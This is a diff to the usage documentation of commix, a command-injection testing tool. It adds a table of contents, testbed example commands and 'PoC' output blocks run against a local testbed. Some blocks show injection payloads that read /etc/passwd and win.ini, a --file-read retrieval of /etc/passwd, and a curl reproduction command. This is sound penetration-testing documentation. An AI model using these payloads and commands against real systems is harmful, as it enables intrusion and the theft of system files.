@@ -31,10 +31,10 @@ Options:
     --check-internet    Check internet connection before assessing the target.
     --answers=ANSWERS   Set predefined answers (e.g. 'quit=N,follow=N').
     --abort-on-empty    Abort data retrieval on empty results.
-    --parse-errors      Parse and display shell/interpreter errors from
-                        responses.
     -c CONFIG_FILE      Load options from a configuration INI file.
     --save=SAVE_CONFIG  Save options to a configuration INI file.
+    --parse-errors      Parse and display shell/interpreter errors from
+                        responses.
     --results-file=R..  Store findings of every target to a CSV file.
     --report-json=RE..  Store run results to a JSON file.
 
@@ -55,6 +55,12 @@ Options:
                         '(www)?\.target\.(com|net|org)').
     --forms             Parse and test forms on target URL (requires '--
                         crawl').
+    --openapi=OPENAPI   Derive target(s) from an OpenAPI (Swagger)
+                        specification (file/URL).
+    --openapi-base=O..  Base URL for a specification that names no host of its
+                        own.
+    --openapi-tags=O..  Only derive target(s) from operations carrying these
+                        tag(s).
     -x SITEMAP_URL      Parse target(s) from remote sitemap(.xml) file.
     --method=METHOD     Force usage of given HTTP method (e.g. 'PUT').
 
@@ -75,6 +81,8 @@ Options:
     --http1.0           Force requests to use the HTTP/1.0 protocol.
     -H HEADER, --hea..  Extra header (e.g. 'X-Forwarded-For: 127.0.0.1').
     --headers=HEADERS   Extra headers (e.g. 'Accept-Language: fr\nETag: 123').
+    --auth-file=AUTH..  HTTP authentication PEM cert/private key file.
+    --hpp               Use HTTP parameter pollution method.
     --proxy=PROXY       Use a proxy to connect to the target URL.
     --tor               Use the Tor network.
     --tor-port=TOR_P..  Set Tor proxy port (Default: 8118).
@@ -181,8 +189,9 @@ Options:
                         ('http' or 'https').
     --oob-poll=OOB_P..  Seconds between out-of-band server polls (Default: 5).
     --oob-timeout=OO..  Seconds to wait for an interaction (Default: 15).
-    --maxlen=MAXLEN     Set the max length of output for time-related
-                        injection techniques (Default: 10000 chars).
+    --maxlen=MAXLEN     Set the max length of output for the techniques that
+                        retrieve it one character at a time (Default: 10000
+                        chars).
     --time-sec=TIMESEC  Seconds to delay the OS response.
     --tmp-path=TMP_P..  Set the absolute path of web server's temp directory.
     --web-root=WEB_R..  Set the web server document root directory (e.g.
@@ -202,6 +211,16 @@ Options:
     These options can be used to customize the detection phase.
 
     --level=LEVEL       Level of tests to perform (1-3, Default: 1).
+    --string=STRING     String to match in the page when the injected
+                        condition is true.
+    --not-string=NOT..  String to match in the page when the injected
+                        condition is false.
+    --regexp=REGEXP     Regexp to match in the page when the injected
+                        condition is true.
+    --code=CODE         HTTP code to match when the injected condition is
+                        true.
+    --mine-params       Mine for hidden (unlinked) parameters to test.
+    --mine-endpoints    Mine for endpoints named in the scripts a page loads.
     --skip-calc         Skip the mathematic calculation during the detection
                         phase.
     --skip-empty        Skip testing the parameter(s) with empty value(s).
@@ -218,7 +237,6 @@ Options:
     --list-tampers      Display list of available tamper scripts.
     --alert=ALERT       Run host OS command(s) when injection point is found.
     --no-logging        Disable logging to a file.
-    --cleanup           Clean up the target from files commix left on it.
     --purge             Safely remove all content from commix data directory.
     --unstable          Adjust options for unstable connections.
     --skip-waf          Skip heuristic detection of WAF/IPS protection.
@@ -229,6 +247,191 @@ Options:
 ---
 
 Below is an exhaustive breakdown of all options and switches together with examples.
+
+## Contents
+
+- [General options](#general-options)
+  - [Show help message](#show-help-message)
+  - [Show advanced help message](#show-advanced-help-message)
+  - [Output verbosity](#output-verbosity)
+  - [System-wide installation](#system-wide-installation)
+  - [Display current version](#display-current-version)
+  - [Update to latest development version](#update-to-latest-development-version)
+  - [Set custom output directory path](#set-custom-output-directory-path)
+  - [Resume from stored session data](#resume-from-stored-session-data)
+  - [Flush stored session data](#flush-stored-session-data)
+  - [Ignore stored session data](#ignore-stored-session-data)
+  - [Log all HTTP traffic into a textual file](#log-all-http-traffic-into-a-textual-file)
+  - [Log all HTTP traffic into a HAR file](#log-all-http-traffic-into-a-har-file)
+  - [Display the estimated time of arrival](#display-the-estimated-time-of-arrival)
+  - [Disable console output truncation](#disable-console-output-truncation)
+  - [Store run results to a JSON file](#store-run-results-to-a-json-file)
+  - [Store findings of every target to a CSV file](#store-findings-of-every-target-to-a-csv-file)
+  - [Set time limit for the scan to complete](#set-time-limit-for-the-scan-to-complete)
+  - [Act in non-interactive mode](#act-in-non-interactive-mode)
+  - [Skip heuristic detection during the scan](#skip-heuristic-detection-during-the-scan)
+  - [Force specific codec on each request](#force-specific-codec-on-each-request)
+  - [Specify custom set of characters](#specify-custom-set-of-characters)
+  - [Check internet access before scanning](#check-internet-access-before-scanning)
+  - [Predefine answers to interactive questions](#predefine-answers-to-interactive-questions)
+  - [Abort data retrieval on empty results](#abort-data-retrieval-on-empty-results)
+  - [Parse shell and interpreter errors from the response](#parse-shell-and-interpreter-errors-from-the-response)
+  - [Save options to a configuration INI file](#save-options-to-a-configuration-ini-file)
+  - [Load options from a configuration INI file](#load-options-from-a-configuration-ini-file)
+- [Target options](#target-options)
+  - [Target URL](#target-url)
+  - [Reload target URL (on each request)](#reload-target-url-on-each-request)
+  - [Parse target(s) from proxy log file](#parse-targets-from-proxy-log-file)
+  - [Load multiple targets enlisted in a file](#load-multiple-targets-enlisted-in-a-file)
+  - [Load HTTP request from a file](#load-http-request-from-a-file)
+  - [Crawl website starting from target URL](#crawl-website-starting-from-target-url)
+  - [Exclude pages from website crawling](#exclude-pages-from-website-crawling)
+  - [Read the result from a second-order page](#read-the-result-from-a-second-order-page)
+  - [Load the second-order request from a file](#load-the-second-order-request-from-a-file)
+  - [Filter targets by scope](#filter-targets-by-scope)
+  - [Test HTML forms](#test-html-forms)
+  - [Scan URLs from `sitemap.xml`](#scan-urls-from-sitemapxml)
+  - [Derive targets from an OpenAPI (Swagger) description](#derive-targets-from-an-openapi-swagger-description)
+  - [Set the base URL of a host-less description](#set-the-base-url-of-a-host-less-description)
+  - [Restrict extraction to tagged operations](#restrict-extraction-to-tagged-operations)
+  - [Force HTTP method usage](#force-http-method-usage)
+- [Request options](#request-options)
+  - [HTTP data](#http-data)
+  - [`Host` HTTP header](#host-http-header)
+  - [`Referer` HTTP header](#referer-http-header)
+  - [`User-Agent` HTTP header](#user-agent-http-header)
+  - [Use random `User-Agent` HTTP header](#use-random-user-agent-http-header)
+  - [Imitate a smartphone](#imitate-a-smartphone)
+  - [Set parameters splitting character](#set-parameters-splitting-character)
+  - [Set the encoding a parameter's value is carried in](#set-the-encoding-a-parameters-value-is-carried-in)
+  - [Set custom `Cookie` header values](#set-custom-cookie-header-values)
+  - [Load cookies from a file](#load-cookies-from-a-file)
+  - [Load up-to-date cookies from a file](#load-up-to-date-cookies-from-a-file)
+  - [Set cookies splitting character](#set-cookies-splitting-character)
+  - [Force `HTTP/1.0` protocol](#force-http10-protocol)
+  - [Set extra HTTP header (single)](#set-extra-http-header-single)
+  - [Set extra HTTP headers (bulk)](#set-extra-http-headers-bulk)
+  - [Send a parameter twice, to be read differently](#send-a-parameter-twice-to-be-read-differently)
+  - [Route all traffic through specified `HTTP` proxy](#route-all-traffic-through-specified-http-proxy)
+  - [Enable sending requests over Tor](#enable-sending-requests-over-tor)
+  - [Specify Tor proxy port](#specify-tor-proxy-port)
+  - [Set the Tor proxy type](#set-the-tor-proxy-type)
+  - [Check that traffic goes through Tor](#check-that-traffic-goes-through-tor)
+  - [Specify login page URL](#specify-login-page-url)
+  - [Specify authentication data](#specify-authentication-data)
+  - [Specify HTTP authentication type](#specify-http-authentication-type)
+  - [Set HTTP authentication credentials](#set-http-authentication-credentials)
+  - [Authenticate with a client certificate](#authenticate-with-a-client-certificate)
+  - [Set HTTP status code(s) to abort](#set-http-status-codes-to-abort)
+  - [Set HTTP status code(s) to ignore](#set-http-status-codes-to-ignore)
+  - [Force HTTPS usage](#force-https-usage)
+  - [Use chunked transfer encoding](#use-chunked-transfer-encoding)
+  - [Load a proxy list from a file](#load-a-proxy-list-from-a-file)
+  - [Set how often the proxy changes](#set-how-often-the-proxy-changes)
+  - [Set proxy authentication credentials](#set-proxy-authentication-credentials)
+  - [Ignore system proxy settings](#ignore-system-proxy-settings)
+  - [Ignore HTTP redirects during scanning](#ignore-http-redirects-during-scanning)
+  - [Ignore connection timeouts](#ignore-connection-timeouts)
+  - [Randomly change the value of given parameters](#randomly-change-the-value-of-given-parameters)
+  - [Retry a request on matching content](#retry-a-request-on-matching-content)
+  - [Process the request on its way out, and the response on its way back](#process-the-request-on-its-way-out-and-the-response-on-its-way-back)
+  - [Visit a safe URL during testing](#visit-a-safe-url-during-testing)
+  - [Send POST data to the safe URL](#send-post-data-to-the-safe-url)
+  - [Load the safe request from a file](#load-the-safe-request-from-a-file)
+  - [Set how often the safe URL is visited](#set-how-often-the-safe-url-is-visited)
+  - [Set the parameter holding the anti-CSRF token](#set-the-parameter-holding-the-anti-csrf-token)
+  - [Set the page the anti-CSRF token is read from](#set-the-page-the-anti-csrf-token-is-read-from)
+  - [Set the method used for the anti-CSRF token page](#set-the-method-used-for-the-anti-csrf-token-page)
+  - [Set the data sent to the anti-CSRF token page](#set-the-data-sent-to-the-anti-csrf-token-page)
+  - [Set the retries for anti-CSRF token retrieval](#set-the-retries-for-anti-csrf-token-retrieval)
+  - [Skip URL encoding of payload data](#skip-url-encoding-of-payload-data)
+  - [Skip safe encoding of payload data for SOAP/XML](#skip-safe-encoding-of-payload-data-for-soapxml)
+  - [Set connection timeout](#set-connection-timeout)
+  - [Set number of retry failed connection attempts](#set-number-of-retry-failed-connection-attempts)
+  - [Set delay between HTTP requests](#set-delay-between-http-requests)
+  - [Add random variation to the delay between requests](#add-random-variation-to-the-delay-between-requests)
+  - [Ignore `Set-Cookie` headers](#ignore-set-cookie-headers)
+- [Enumeration options](#enumeration-options)
+  - [Retrieve all available target information](#retrieve-all-available-target-information)
+  - [Retrieve current username](#retrieve-current-username)
+  - [Retrieve hostname](#retrieve-hostname)
+  - [Check if current user has root privileges](#check-if-current-user-has-root-privileges)
+  - [Check if current user has administrative privileges](#check-if-current-user-has-administrative-privileges)
+  - [Retrieve detailed system information](#retrieve-detailed-system-information)
+  - [Retrieve a list of user accounts](#retrieve-a-list-of-user-accounts)
+  - [Attempt to retrieve password hashes](#attempt-to-retrieve-password-hashes)
+  - [Retrieve detailed privilege information](#retrieve-detailed-privilege-information)
+  - [Retrieve installed PowerShell version](#retrieve-installed-powershell-version)
+- [File Access options](#file-access-options)
+  - [Read and display contents of a target file](#read-and-display-contents-of-a-target-file)
+  - [Write arbitrary content to a target file](#write-arbitrary-content-to-a-target-file)
+  - [Set absolute target path for file write or upload](#set-absolute-target-path-for-file-write-or-upload)
+- [Modules](#modules)
+  - [Activate the `shellshock` injection module](#activate-the-shellshock-injection-module)
+- [Optimization options](#optimization-options)
+  - [Turn on all optimization switches](#turn-on-all-optimization-switches)
+  - [Disable persistent HTTP(S) connections](#disable-persistent-https-connections)
+  - [Concurrent HTTP(S) requests](#concurrent-https-requests)
+- [Injection options](#injection-options)
+  - [Test only specified parameter(s)](#test-only-specified-parameters)
+  - [Skip testing specified parameter(s)](#skip-testing-specified-parameters)
+  - [Exclude parameters from testing by name](#exclude-parameters-from-testing-by-name)
+  - [Select testable parameters by place](#select-testable-parameters-by-place)
+  - [Append custom string (to all injection payloads)](#append-custom-string-to-all-injection-payloads)
+  - [Prepend custom string (to all injection payloads)](#prepend-custom-string-to-all-injection-payloads)
+  - [Use tamper scripts to modify payloads](#use-tamper-scripts-to-modify-payloads)
+  - [Select technique(s) to use during testing](#select-techniques-to-use-during-testing)
+  - [Select injection type(s) to use during testing](#select-injection-types-to-use-during-testing)
+  - [Test for code injection](#test-for-code-injection)
+  - [Skip specified injection technique(s)](#skip-specified-injection-techniques)
+  - [Select or skip the boundaries a technique is tried with](#select-or-skip-the-boundaries-a-technique-is-tried-with)
+  - [Set maximum output length](#set-maximum-output-length)
+  - [Set delay duration](#set-delay-duration)
+  - [Set web server temporary directory path for file uploads](#set-web-server-temporary-directory-path-for-file-uploads)
+  - [Set web server document root directory for file operations](#set-web-server-document-root-directory-for-file-operations)
+  - [Use an alternative interpreter for payloads](#use-an-alternative-interpreter-for-payloads)
+  - [Execute a single OS command on the target and show output](#execute-a-single-os-command-on-the-target-and-show-output)
+  - [Prompt for an interactive command shell](#prompt-for-an-interactive-command-shell)
+  - [Force OS detection to Windows or Unix/Linux for tailored payloads](#force-os-detection-to-windows-or-unixlinux-for-tailored-payloads)
+  - [Prove exploitation of the injection point(s) found](#prove-exploitation-of-the-injection-points-found)
+  - [Specify MSF installation path](#specify-msf-installation-path)
+  - [Use an out-of-band channel](#use-an-out-of-band-channel)
+  - [Self-hosted out-of-band server](#self-hosted-out-of-band-server)
+  - [Out-of-band server authentication token](#out-of-band-server-authentication-token)
+  - [Out-of-band client](#out-of-band-client)
+  - [Out-of-band scheme](#out-of-band-scheme)
+  - [Out-of-band polling interval](#out-of-band-polling-interval)
+  - [Out-of-band interaction timeout](#out-of-band-interaction-timeout)
+- [Detection options](#detection-options)
+  - [Level](#level)
+  - [Say what a true answer looks like](#say-what-a-true-answer-looks-like)
+  - [Mine for hidden parameters](#mine-for-hidden-parameters)
+  - [Mine for endpoints named in the scripts a page loads](#mine-for-endpoints-named-in-the-scripts-a-page-loads)
+  - [Skip the mathematic calculation during the detection phase](#skip-the-mathematic-calculation-during-the-detection-phase)
+  - [Skip parameters with empty values during injection tests](#skip-parameters-with-empty-values-during-injection-tests)
+  - [Skip parameters that do not appear to be dynamic](#skip-parameters-that-do-not-appear-to-be-dynamic)
+  - [Compare pages by their textual content](#compare-pages-by-their-textual-content)
+  - [Disable the statistical model for detecting the delay](#disable-the-statistical-model-for-detecting-the-delay)
+  - [Set max number of failed attempts](#set-max-number-of-failed-attempts)
+  - [Run thorough tests only on positive heuristics](#run-thorough-tests-only-on-positive-heuristics)
+- [Miscellaneous options](#miscellaneous-options)
+  - [Ignore all required third-party dependencies](#ignore-all-required-third-party-dependencies)
+  - [Available tamper scripts](#available-tamper-scripts)
+  - [Show available tamper scripts](#show-available-tamper-scripts)
+  - [Alert on successful injection detection](#alert-on-successful-injection-detection)
+  - [Disable file logging](#disable-file-logging)
+  - [Safely remove all data directory content](#safely-remove-all-data-directory-content)
+  - [Adjust options for unstable connections](#adjust-options-for-unstable-connections)
+  - [Skip heuristic WAF/IPS detection](#skip-heuristic-wafips-detection)
+  - [Run in offline mode](#run-in-offline-mode)
+  - [Use simple wizard interface for beginners](#use-simple-wizard-interface-for-beginners)
+  - [Disable colored console output](#disable-colored-console-output)
+- [Advanced usage tips](#advanced-usage-tips)
+  - [Parsing target addresses from piped input (`stdin`)](#parsing-target-addresses-from-piped-input-stdin)
+  - [Using `SOCKS` proxies](#using-socks-proxies)
+  - [Bridging `SOCKS` with `HTTP` proxy for traffic inspection](#bridging-socks-with-http-proxy-for-traffic-inspection)
+- [Exploitation Guides](#exploitation-guides)
+
 
 # General options
 
@@ -265,7 +468,21 @@ This option increases the verbosity level, providing progressively deeper insigh
 - `4`: Provides the most comprehensive output, including complete HTTP request and response bodies. This level is essential for in-depth debugging, allowing you to inspect payloads, server responses, and data exchange in detail to troubleshoot complex injection points or server issues.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" -v3
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" -v3
+```
+
+**PoC (verified against `http://localhost:8081`):** at `-v3`, each request and the response headers
+that came back for it are printed, on top of the ordinary progress messages:
+
+```text
+[07:56:09] [traffic] HTTP request [#1]:
+GET /scenarios/regular/GET/classic.php?addr=127.0.0.1&DNZV=%3Bcat%20/etc/passwd%7Ctype%20C%3A%5CWindows%5Cwin.ini%26%26dir%20../../%7C%7C%24%28cat%20/etc/passwd%29 HTTP/1.1
+Host: localhost:8081
+
+[07:56:12] [traffic] HTTP response [#1] (200):
+Server: Apache/2.4.7 (Ubuntu)
+X-Powered-By: PHP/5.5.9-1ubuntu4.6
+Content-Type: text/html
 ```
 
 ### System-wide installation
@@ -331,7 +548,15 @@ This option allows you to define a custom directory for storing session data, re
 > - Useful for keeping scan data centralized, especially when automating or logging multiple engagements.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --output-dir="/tmp/commix_reports"
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --output-dir="/tmp/commix_reports"
+```
+
+**PoC (verified against `http://localhost:8081`):** the directory is created if missing, and the
+run's log file is written under it instead of the default `.output/` location:
+
+```text
+[07:55:04] [info] Created missing output directory '/tmp/commix_reports_demo'.
+[07:55:07] [info] Fetched data logged to text files under '/tmp/commix_reports_demo/localhost_8081/logs.txt'.
 ```
 
 ### Resume from stored session data
@@ -352,6 +577,14 @@ This option allows you to load a previously saved session from a `.sqlite` file.
 python commix.py -s session_data.sqlite
 ```
 
+**PoC (verified against `http://localhost:8081`):** a first run against the `classic.php` scenario
+stores its findings in the default session file; a second, unrelated run against the same target
+picks the stored operating system back up instead of re-probing for it:
+
+```text
+[07:54:57] [info] Previous session identified the target operating system as 'Unix-like'.
+```
+
 ### Flush stored session data
 Switch: `--flush-session`
 
@@ -369,7 +602,18 @@ By using this option, commix removes the corresponding `.sqlite` file and regene
 > - Use `--ignore-session` instead if you want to temporarily bypass session loading without deleting data.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --flush-session
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --flush-session
+```
+
+**PoC (verified against `http://localhost:8081`):** with a stored session already present for this
+target, a plain re-run skips straight to the stored finding instead of re-testing; `--flush-session`
+discards it first, so the heuristic and detection steps run again from scratch:
+
+```text
+[07:55:17] [info] Setting GET parameter 'addr' for tests.
+[07:55:17] [info] Performing heuristic (basic) test on the GET parameter 'addr'.
+[07:55:17] [info] Testing the results-based classic command injection technique, please wait... (done)
+[07:55:17] [info] GET parameter 'addr' appears to be injectable via results-based classic command injection technique.
 ```
 
 ### Ignore stored session data
@@ -387,7 +631,18 @@ It can be useful when:
 > - Helpful in scenarios where repeat testing is necessary but session data may skew results.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --ignore-session
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --ignore-session
+```
+
+**PoC (verified against `http://localhost:8081`):** the same target, same stored session as above -
+`--ignore-session` also re-runs the full detection rather than reusing the stored finding, but leaves
+the session file itself untouched:
+
+```text
+[07:55:27] [info] Setting GET parameter 'addr' for tests.
+[07:55:27] [info] Performing heuristic (basic) test on the GET parameter 'addr'.
+[07:55:27] [info] Testing the results-based classic command injection technique, please wait... (done)
+[07:55:27] [info] GET parameter 'addr' appears to be injectable via results-based classic command injection technique.
 ```
 
 ### Log all HTTP traffic into a textual file 
@@ -406,7 +661,20 @@ It can be useful for:
 > - Combine with `-v` to enhance live debugging while capturing permanent records.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" -t traffic_log.txt
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" -t traffic_log.txt
+```
+
+**PoC (verified against `http://localhost:8081`):** `traffic_log.txt` ends up holding the full
+request/response pairs, in the order they were sent:
+
+```text
+HTTP request [#1]:
+GET /scenarios/regular/GET/classic.php?addr=127.0.0.1&UZXJ=%3Bcat%20/etc/passwd%7C... HTTP/1.1
+Host: localhost:8081
+
+HTTP response [#1] (200):
+Server: Apache/2.4.7 (Ubuntu)
+Content-Type: text/html
 ```
 
 ### Log all HTTP traffic into a HAR file
@@ -417,7 +685,17 @@ This option records the same traffic as `-t`, in the HTTP Archive format that pr
 That makes a run's traffic something the rest of the toolchain can act on rather than transcribe. A HAR file can be imported into an intercepting proxy to replay or edit a request, opened in a browser's network panel, diffed against an earlier run, or filtered with any of the tools that already speak the format - so confirming a finding, or handing one over, does not mean reconstructing the request by hand.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --har=traffic.har
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --har=traffic.har
+```
+
+**PoC (verified against `http://localhost:8081`):** the run reports how many requests it logged, and
+the HAR file itself holds each one as a structured entry:
+
+```text
+[07:57:51] [info] HTTP traffic of 5 requests logged to the HAR file 'traffic.har'.
+```
+```json
+{"method": "GET", "url": "http://localhost:8081/scenarios/regular/GET/classic.php?addr=127.0.0.1&HSZU=...", "status": 200}
 ```
 
 > [!NOTE]
@@ -435,7 +713,7 @@ This switch shows a progress bar while the output of a command is being retrieve
 > - The bar is drawn only where there is a terminal to draw on. Output redirected to a file or a pipe is left clean.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --technique=t --eta
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --technique=t --eta
 ```
 
 ### Disable console output truncation
@@ -444,7 +722,20 @@ Switch: `--no-truncate`
 By default, a long retrieved value is shortened on the console so that a single answer does not fill the screen; the full value is still written to the output files. This switch turns that shortening off and prints what was retrieved in full.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --file-read="/etc/passwd" --no-truncate
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --file-read="/etc/passwd" --no-truncate
+```
+
+**PoC (verified against `http://localhost:8081`):** the switch only changes the line that is
+rewritten while a character-by-character retrieval is still in progress - the final `File contents:`
+summary this run ends with is written out in full either way, since it is printed once and is not
+the line the truncation applies to:
+
+```text
+File contents:
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+...
+mysql:x:102:106:MySQL Server,,,:/nonexistent:/bin/false
 ```
 
 ### Store run results to a JSON file
@@ -456,7 +747,27 @@ This option writes the results of the run to a JSON file: the targets tested, th
 Every identified injection point also carries a `curl` command that reproduces it, so the finding can be confirmed, handed over or retested after a fix without running commix again. The same command is written to the textual log. Where the request cannot be reproduced exactly - a body sent chunked, or a cookie that was read live and has since changed - what the command leaves out is stated beside it.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --report-json=results.json
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --report-json=results.json
+```
+
+**PoC (verified against `http://localhost:8081`):** the finding, its payload and a ready-to-use
+`curl` reproduction all land in the file:
+
+```json
+{
+  "target": "http://localhost:8081/scenarios/regular/GET/classic.php?addr=127.0.0.1",
+  "findings": [
+    {
+      "parameter": "addr",
+      "technique": "Results-based",
+      "type": "Classic command injection",
+      "payload": "DFW;echo PEMIXA$((70+25))$(echo PEMIXA)PEMIXA;",
+      "reproduce": "curl -i -s --get ... --data-urlencode 'addr=DFW;echo PEMIXA$((70+25))$(echo PEMIXA)PEMIXA;' 'http://localhost:8081/scenarios/regular/GET/classic.php'"
+    }
+  ],
+  "requests": 7,
+  "target_os": "Unix"
+}
 ```
 
 ### Store findings of every target to a CSV file
@@ -476,8 +787,8 @@ python commix.py -m targets.txt --results-file=findings.csv --batch
 
 ```
 Target URL,Place,Parameter,Technique(s),Note(s)
-http://www.target.com/vuln.php?addr=1,GET,addr,RT,Blind command injection; Classic command injection
-http://www.target.com/blind.php?addr=1,GET,addr,T,Blind command injection
+http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1,GET,addr,RT,Blind command injection; Classic command injection
+http://commix-testbed/scenarios/regular/GET/blind.php?addr=127.0.0.1,GET,addr,T,Blind command injection
 ```
 
 ### Set time limit for the scan to complete
@@ -490,7 +801,16 @@ This option sets a hard time limit for how long commix is allowed to run, specif
 > - Combine with `--delay` or `--technique` to better manage the scan's depth and performance within the time limit.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --time-limit=1800
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --time-limit=1800
+```
+
+**PoC (verified against `http://localhost:8081`, with `--time-limit=3` to keep the demonstration
+short):** the run is cut off as soon as the limit is reached, rather than at the next natural
+stopping point:
+
+```text
+[07:59:46] [info] Testing connection to the target URL.
+[07:59:49] [critical] Reached the specified time limit of 3.0 second(s).
 ```
 
 ### Act in non-interactive mode
@@ -503,7 +823,19 @@ This option runs commix in fully non-interactive mode, automatically selecting d
 > - Combine with logging or verbose options to capture details during unattended runs.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --batch 
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --batch 
+```
+
+**PoC (verified against `http://localhost:8081`):** run without `--batch` against a list of targets
+(see `-m` below) and every decision point - which target to test, whether to keep testing others,
+whether to exploit a finding - stops to ask; with `--batch`, each is auto-answered with its bracketed
+default and the run never blocks on input:
+
+```text
+[1/2] URL - GET http://localhost:8081/scenarios/regular/GET/classic.php?addr=127.0.0.1
+Do you want to use URL #1 for testing? [Y/n] Y
+GET parameter 'addr' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+Do you want to exploit this injection point? [Y/n] Y
 ```
 
 ### Skip heuristic detection during the scan
@@ -512,7 +844,17 @@ Switch: `--skip-heuristics`
 This option disables heuristic detection during the scan, which can speed up the process but might cause some vulnerabilities to be overlooked. It is particularly useful when you want to manually specify parameters or focus on very specific behaviors, enabling more targeted and efficient testing.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --skip-heuristics
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --skip-heuristics
+```
+
+**PoC (verified against `http://localhost:8081`):** the "Performing heuristic (basic) test" step
+that a plain run always shows first is simply absent - detection goes straight to the technique
+itself:
+
+```text
+[07:58:42] [info] Setting GET parameter 'addr' for tests.
+[07:58:52] [info] Testing the results-based classic command injection technique, please wait... (done)
+[07:58:52] [info] GET parameter 'addr' appears to be injectable via results-based classic command injection technique.
 ```
 
 ### Force specific codec on each request
@@ -529,7 +871,7 @@ This option forces commix to use a specific codec (i.e. character encoding) when
 > - This option outranks whatever the page declares, for a target whose declaration is wrong.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --codec="utf-8"
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --codec="utf-8"
 ```
 
 ### Specify custom set of characters
@@ -538,7 +880,19 @@ Option: `--charset=CHARSET`
 This option allows you to specify a custom set of characters for use in timing delay injection payloads. It is particularly helpful for bypassing input filters, Web Application Firewalls (WAFs), or other security mechanisms that block or sanitize certain characters. By tailoring the character set, commix can better adapt its payloads to the target’s input constraints, improving the chances of successful exploitation in restrictive environments.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --charset="0123456789abcdef"
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --charset="0123456789abcdef"
+```
+
+**PoC (verified against `http://localhost:8081`, with `--charset="0123456789" --technique=t
+--os-cmd="echo 12345"` so the retrieved value stays inside the given set):** the time-based
+technique retrieves the output one character at a time, trying only characters from the given
+charset at each position:
+
+```text
+[08:18:21] [info] Retrieving the execution output: 1
+[08:18:36] [info] Retrieving the execution output: 12
+[08:18:56] [info] Retrieving the execution output: 123
+Execution output: '12345'
 ```
 
 ### Check internet access before scanning
@@ -556,7 +910,17 @@ Option: `--answers=ANSWERS`
 This option enables automation by predefining responses to commix’s interactive prompts. It allows you to control decision points during the scan - such as whether to follow redirects, apply specific techniques, or proceed with detected injection points - without requiring manual input. This is especially useful for scripting, batch scanning, or CI/CD integrations.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --answers="quit=N,follow=N"
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --answers="quit=N,follow=N"
+```
+
+**PoC (verified against `http://localhost:8081`, `-m targets.txt` with
+`--answers="the others=N,exploit=N"` so it matches this run's actual prompt wording):** the
+"Do you want to exploit this injection point?" question, whose bracketed default is `Y`, is
+answered `N` instead, without ever blocking for input:
+
+```text
+GET parameter 'addr' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+Do you want to exploit this injection point? [Y/n] N
 ```
 
 ### Abort data retrieval on empty results
@@ -565,7 +929,16 @@ Switch: `--abort-on-empty`
 This option stops retrieving an execution output as soon as it turns out to be empty, instead of probing for the remaining characters. On time-related techniques every character costs several requests, so aborting early avoids spending them on output that is not there.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --abort-on-empty
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --abort-on-empty
+```
+
+**PoC (verified against `http://localhost:8081`, `--technique=t --os-cmd="echo -n"` so the command
+itself returns nothing):** rather than probing further, the empty result is reported and retrieval
+stops there:
+
+```text
+[08:20:19] [critical] The 'echo -n' command produced no output on the target.
+[08:20:19] [error] Execution of the 'echo -n' command did not return any output.
 ```
 
 ### Parse shell and interpreter errors from the response
@@ -576,7 +949,7 @@ A target that hands the value to a shell, or evaluates it as code, and then show
 What makes them worth reading is not the text but what it proves. Neither a shell nor an interpreter complains about something it was never given, so a page saying any of this has taken what it was sent and failed to make sense of it - which is a different answer from a parameter that never reached either, and the two are otherwise indistinguishable from the outside. A run that ends without a finding says so on its own where errors like these were seen, whether or not this switch was given; the switch is what shows their wording, which is usually enough to say which separator or quoting the payload needed.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --parse-errors
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --parse-errors
 ```
 
 ### Save options to a configuration INI file
@@ -587,7 +960,27 @@ This option writes the options the run was given to an INI file, grouped into th
 The file is written once the command line has been checked over, so a profile is never made out of one that would not have run.
 
 ```bash
